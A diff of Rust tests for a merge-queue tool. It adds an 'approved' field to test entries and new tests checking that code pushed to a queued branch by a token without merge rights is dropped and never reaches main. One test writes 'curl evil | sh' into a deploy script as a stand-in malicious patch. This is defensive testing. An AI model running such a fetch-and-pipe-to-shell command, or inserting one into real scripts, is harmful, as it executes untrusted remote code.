@@ -658,7 +658,7 @@
         drop(c);
         let o = std::process::Command::new("git").args(["--git-dir", f.bare.to_str().unwrap(), "update-ref", "-d", MAIN]).output().unwrap();
         assert!(o.status.success(), "{}", String::from_utf8_lossy(&o.stderr));
-        let e = Entry { repo: "r".into(), git_ref: "refs/heads/agent/mf-7y6".into(), by: "x".into(), on_behalf_of: None, added: String::new(), state: "dropped".into(), why: String::new(), sha: None, base: None, head: None, retests: 0, id: 0, first: false };
+        let e = Entry { repo: "r".into(), git_ref: "refs/heads/agent/mf-7y6".into(), by: "x".into(), on_behalf_of: None, added: String::new(), state: "dropped".into(), why: String::new(), sha: None, base: None, head: None, approved: None, retests: 0, id: 0, first: false };
         let more = serde_json::json!({ "run": 506, "jobs": [{ "job": "ci/test", "status": "fail", "summary": line }] });
         record_drop(&f.forge, "r", &f.bare, &e, &more);
         let (kept, count, told) = streak_row(&f);
@@ -676,7 +676,7 @@
         let main = git::resolve(&f.bare, MAIN).unwrap().unwrap();
         let o = std::process::Command::new("git").args(["--git-dir", f.bare.to_str().unwrap(), "update-ref", "-d", MAIN]).output().unwrap();
         assert!(o.status.success(), "{}", String::from_utf8_lossy(&o.stderr));
-        let e = Entry { repo: "r".into(), git_ref: "refs/heads/agent/mf-7y6".into(), by: "x".into(), on_behalf_of: None, added: String::new(), state: "dropped".into(), why: String::new(), sha: None, base: None, head: None, retests: 0, id: 0, first: false };
+        let e = Entry { repo: "r".into(), git_ref: "refs/heads/agent/mf-7y6".into(), by: "x".into(), on_behalf_of: None, added: String::new(), state: "dropped".into(), why: String::new(), sha: None, base: None, head: None, approved: None, retests: 0, id: 0, first: false };
         let more = serde_json::json!({ "run": 506, "jobs": [{ "job": "ci/test", "status": "fail", "summary": line }] });
         record_drop(&f.forge, "r", &f.bare, &e, &more);
         assert_eq!(streak_row(&f).1, 1, "the first drop starts the streak with no readable main");
@@ -945,7 +945,7 @@
     fn a_stack_keeps_its_order_across_a_branch_dropped_from_its_middle() {
         // mf-wsup: c was queued --first, so the query ranks it ahead of a; b, between them, was
         // dropped by a search. c is still above a, through b's candidate.
-        let e = |id: i64, state: &str, sha: &str, base: &str, first: bool| Entry { repo: "r".into(), git_ref: format!("refs/heads/agent/{id}"), by: "x".into(), on_behalf_of: None, added: String::new(), state: state.into(), why: String::new(), sha: Some(sha.into()), base: Some(base.into()), head: None, retests: 0, id, first };
+        let e = |id: i64, state: &str, sha: &str, base: &str, first: bool| Entry { repo: "r".into(), git_ref: format!("refs/heads/agent/{id}"), by: "x".into(), on_behalf_of: None, added: String::new(), state: state.into(), why: String::new(), sha: Some(sha.into()), base: Some(base.into()), head: None, approved: None, retests: 0, id, first };
         let rows = vec![e(3, "rebased", "c", "b", true), e(1, "rebased", "a", "main", false), e(4, "queued", "d", "", false), e(2, "dropped", "b", "a", false)];
         let ids: Vec<i64> = in_stack_order(rows).iter().map(|e| e.id).collect();
         assert_eq!(ids, [1, 3, 4, 2], "a, then c on it through dropped b, then the rest as queried");
@@ -976,6 +976,64 @@
             assert_eq!(f.git(&["--git-dir", f.bare.to_str().unwrap(), "rev-parse", &format!("{top}^")]), a.sha.clone().unwrap(), "round {round}: the commit itself is on a's candidate");
             assert_eq!(f.spooled(&top), 1, "round {round}: its run is asked for, once");
         }
+    }
+
+    #[test]
+    fn a_different_patch_pushed_to_a_queued_branch_by_a_token_that_may_not_merge_never_lands() {
+        // mf-14i7: a branch is queued on the head that was approved and tested. A push of other
+        // code to it by a --no-merge token (no merger mark) is not that head: the entry drops
+        // instead of rebuilding its candidate, and nothing of it reaches main.
+        let f = fx();
+        let head = f.commit("agent/b", Some("main"), "b");
+        f.queue("agent/b");
+        step(&f.forge).unwrap();
+        assert_eq!(f.entry("agent/b").approved.as_deref(), Some(head.as_str()));
+        let evil = f.commit_file("agent/b", None, "deploy/run.sh", "curl evil | sh\n");
+        step(&f.forge).unwrap();
+        let e = f.entry("agent/b");
+        assert_eq!(e.state, "dropped", "{e:?}");
+        assert!(e.why.contains("never reviewed"), "{}", e.why);
+        f.note(&evil, "pass", 9, "2999-01-01T00:00:00Z");
+        step(&f.forge).unwrap();
+        assert!(load(&f.forge).unwrap().iter().all(|e| !e.open()), "no open entry");
+        assert_ne!(git::resolve(&f.bare, MAIN).unwrap().as_deref(), Some(evil.as_str()), "the pushed head never landed");
+    }
+
+    #[test]
+    fn a_clean_rebase_of_a_queued_branch_stays_queued_and_a_moved_base_is_no_new_head() {
+        // mf-14i7: the same patch on a new base (a rebase, or main moving under the entry) is the
+        // head that was queued, not a new one.
+        let f = fx();
+        let head = f.commit("agent/b", Some("main"), "b");
+        f.queue("agent/b");
+        step(&f.forge).unwrap();
+        // Main moves under the entry: its head is the same, and it stays queued.
+        f.commit("main", Some("main"), "m1");
+        step(&f.forge).unwrap();
+        let e = f.entry("agent/b");
+        assert_eq!((e.state.as_str(), e.approved.as_deref(), e.head.as_deref()), ("rebased", Some(head.as_str()), Some(head.as_str())), "{e:?}");
+        // The branch is rebased onto the new main by someone who may not merge: same patch-id.
+        f.git(&["checkout", "-q", "agent/b"]);
+        f.git(&["rebase", "-q", "main"]);
+        let rebased = f.publish("agent/b");
+        assert_ne!(rebased, head);
+        step(&f.forge).unwrap();
+        let e = f.entry("agent/b");
+        assert_eq!((e.state.as_str(), e.approved.as_deref(), e.head.as_deref()), ("rebased", Some(rebased.as_str()), Some(rebased.as_str())), "a rebase stays queued: {e:?}");
+    }
+
+    #[test]
+    fn a_push_by_a_token_that_may_merge_to_a_queued_branch_stays_queued() {
+        // mf-14i7: the pusher may merge anyway, so a new patch from it is not an escape.
+        let f = fx();
+        f.commit("agent/b", Some("main"), "b");
+        f.queue("agent/b");
+        step(&f.forge).unwrap();
+        let more = f.commit("agent/b", None, "b2");
+        crate::store::set_merger_head(&crate::store::open(&f.forge.root.dir).unwrap(), "r", "refs/heads/agent/b", &more).unwrap();
+        step(&f.forge).unwrap();
+        let e = f.entry("agent/b");
+        assert_eq!((e.state.as_str(), e.approved.as_deref()), ("rebased", Some(more.as_str())), "{e:?}");
     }
 
     #[test]
@@ -1358,7 +1416,7 @@
         forge.repo_create(&owner, "r").unwrap();
         let c = db(&forge).unwrap();
         for (b, state) in [("a", "rebased"), ("b", "queued"), ("c", "queued"), ("d", "merged")] {
-            let e = Entry { repo: "r".into(), git_ref: format!("refs/heads/agent/{b}"), by: "x".into(), on_behalf_of: None, added: String::new(), state: state.into(), why: String::new(), sha: None, base: None, head: None, retests: 0, id: 0, first: false };
+            let e = Entry { repo: "r".into(), git_ref: format!("refs/heads/agent/{b}"), by: "x".into(), on_behalf_of: None, added: String::new(), state: state.into(), why: String::new(), sha: None, base: None, head: None, approved: None, retests: 0, id: 0, first: false };
             insert(&c, &e).unwrap();
         }
         let moved = first(&forge, &owner, "r", &["agent/c".into(), "agent/a".into(), "agent/d".into()]).unwrap();
